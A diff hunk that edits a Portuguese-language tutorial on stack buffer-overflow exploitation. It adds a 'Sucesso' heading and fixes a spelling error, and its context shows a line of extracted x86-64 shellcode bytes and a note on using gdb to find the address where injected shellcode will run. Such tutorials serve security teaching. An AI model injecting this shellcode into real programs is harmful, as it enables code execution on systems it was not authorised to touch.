@@ -600,7 +600,9 @@ term@sec$ objdump -d shell | ./extract.awk
 \x48\x89\xe7\x48\x31\xf6\x48\x31\xd2\x0f\x05\xb0\x3c\x48\x31\xff\x0f\x05
 ```
 
-Para executar o *shellcode* injetado no *buffer* é necessário descrobrir o endereço de onde o código será inserido.
+### Sucesso
+
+Para executar o *shellcode* injetado no *buffer* é necessário descobrir o endereço de onde o código será inserido.
 Para essa tarefa é possível utilizar o comando `x` do `gdb`, que apresenta o conteúdo de memória de um dado endereço.
 
 ```gdb
